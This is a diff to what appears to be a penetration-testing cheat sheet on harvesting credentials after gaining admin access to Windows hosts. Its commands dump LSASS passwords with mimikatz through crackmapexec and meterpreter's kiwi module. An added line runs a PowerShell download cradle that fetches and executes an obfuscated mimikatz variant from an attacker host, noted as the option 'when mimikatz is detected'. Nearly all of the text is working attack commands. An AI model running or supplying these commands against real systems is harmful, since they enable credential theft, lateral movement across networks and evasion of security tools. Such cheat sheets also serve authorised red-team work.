@@ -193,7 +193,8 @@ msf exploit(windows/smb/psexec) > run
 From a remote admin access, quick win are:
 * extract other passwords from the LSASS process using `mimikatz`  
 ```
-crackmapexec -u <USERNAME> -p <PASSWORD> <IP_RANGE> -M mimikatz  // for distributed pwn  
+crackmapexec -u <USERNAME> -p <PASSWORD> <IP_RANGE> -M mimikatz // for distributed pwn  
+crackmapexec -d <DOMAIN> -u <USERNAME> -p <PASSWORD> <IP_RANGE> -X "Invoke-Expression (New-Object Net.Webclient).downloadstring('http://<MY_IP>/inv-mimidogz.ps1');Invoke-Mimidogz" // when mimikatz is detected
 meterpreter> load kiwi                                           // from a meterpreter session
 meterpreter> creds_all
 ```
